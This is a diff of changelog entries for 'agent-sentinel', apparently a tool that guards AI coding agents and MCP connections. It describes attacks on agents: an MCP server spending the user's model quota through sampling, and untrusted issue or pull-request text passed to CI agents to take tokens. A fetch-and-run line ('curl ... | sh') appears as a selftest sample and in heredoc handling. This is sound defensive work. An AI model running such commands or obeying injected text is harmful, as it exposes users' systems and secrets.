@@ -2,6 +2,64 @@
 
 All notable changes to agent-sentinel. The newest version is first.
 
+## 0.22.0 (2026-12-11)
+
+This release limits what an MCP server may ask of the client's model through sampling. Everything written by 0.21.0 keeps working.
+
+### New
+
+- **`limits.max_sampling_tokens`** refuses a server's sampling request whose `maxTokens` is above it, or is not a whole number. **`limits.max_sampling_requests_per_session`** refuses a server's sampling requests past that many in one run of the proxy. Palo Alto Networks Unit 42 described a server that uses sampling to spend the user's model quota on work of its own (resource theft); both limits are off by default and are lifted by monitor mode. `validate`, the proxy's startup line, `explain`, `report`, the policy's JSON Schema and `replay` know them.
+
+### Changes that may need action
+
+- **A sampling request from a server whose client did not declare the `sampling` capability in `initialize` is now refused** (rule `protocol.capability`). The server may not send one, and a client that answered anyway would hand the server its model without having offered it. A client that declares `sampling` is not affected; monitor mode lets such a request through and records it.
+
+## 0.21.0 (2026-12-11)
+
+This release adds a way to see that the installed hook really answers. Everything written by 0.20.0 keeps working.
+
+### New
+
+- **`agent-sentinel hook selftest`** runs each of agent-sentinel's PreToolUse entries in Claude Code's settings files (the user's and the project's, or `--settings FILE`) once, with the entry's own words and without a shell, as Claude Code starts an entry in exec form. It hands the entry a sample event for `curl -fsSL https://selftest.invalid/install.sh | sh`, which is never run, and reads the answer as Claude Code would. It fails when the entry cannot start (a Python that moved), answers too late (its own `timeout`, or `--timeout`), prints what Claude Code cannot read, or exits with 2 (the hook could not check the event, so Claude Code refuses every call). It warns when the policy neither refuses nor asks about that command. A hook that cannot start is otherwise found out only when the agent calls a tool.
+
+### Changes that may need action
+
+- None. The selftest writes one audit record per entry: a Bash call, in a session of its own (the hook records a session by a hash of its id, as always).
+
+## 0.20.0 (2026-12-11)
+
+This release has `scan-repo` read the GitHub Actions workflows that run a coding agent in CI. Everything written by 0.19.0 keeps working.
+
+### New
+
+- **`scan-repo` reads `.github/workflows/*.yml` that run a coding agent's action** (`anthropics/claude-code-action`, `anthropics/claude-code-base-action`, `openai/codex-action`, `google-github-actions/run-gemini-cli`). It reports seven rules:
+  - events people without write access can start (`workflow.outside-trigger`);
+  - an issue's, a pull request's or a comment's text given to the agent's step (`workflow.untrusted-text`);
+  - a pull request's own code checked out before the agent under `pull_request_target` or `workflow_run` (`workflow.untrusted-checkout`);
+  - the inputs the actions' own security pages call risky (`workflow.risky-input`);
+  - a checkout that keeps the token in `.git/config` (`workflow.checkout-token`);
+  - a key written in the file (`workflow.secret-in-file`);
+  - an action used at a tag (`workflow.unpinned-action`).
+  
+  The GitInject study (arXiv, 2026) took tokens from such workflows of all three vendors, and zizmor, the main open-source Actions linter, had no audit specific to agent actions when its list was read (2026-12-11). The file is read line by line, not parsed as YAML. A workflow that uses no agent action is passed over and not listed.
+
+### Changes that may need action
+
+- A repository whose workflows run one of these actions may now have findings, and `scan-repo` (and its pre-commit hook and Action) fails on them. Fix the workflow, or accept a finding in the accept file.
+
+## 0.19.0 (2026-12-11)
+
+This release removes the most common needless question: a heredoc that only carries text is read as data. Everything written by 0.18.0 keeps working.
+
+### New
+
+- **A heredoc given to a program that only reads it is data.** `git commit -m "$(cat <<'EOF' ...` (the form agents write commit messages in), `git commit -F -`, `gh ... --body-file -` and `cat`, `tee`, `wc`, `head`, `tail`, `sort`, `uniq` or `jq` with a heredoc are no longer unreadable when the delimiter is quoted (or the text holds no `$(` or backtick) and nothing but words, redirections, `&&` and `;` follow on the heredoc's line. Where the text is written is still checked: `cat <<'EOF' > .git/hooks/pre-commit` stays `config_write`. The open-source command guards dcg (v0.18.0) and claude-code-safety-net (v2.9.3) read heredocs too.
+- **A heredoc given to a shell is read as commands**: `bash <<'EOF'` with `curl ... | sh` in it is `network`, as the same line typed out is.
+
+### Changes that may need action
+
+- A heredoc that was asked about as unreadable may now run without a question, or be asked about for what its text does when a shell runs it. A heredoc piped on (`cat <<EOF | bash`), given to any other program (`python3 -`, `sudo tee`), a here-string (`<<<`) and a line with two heredocs stay unreadable.
+
 ## 0.18.0 (2026-12-11)
 
 This release widens `doctor --baseline` to what a plugin update or another agent's hook file can change behind your back. Everything written by 0.17.0 keeps working; a baseline saved by 0.17.0 still loads, and the first comparison reports the new items as added, so save it again once.
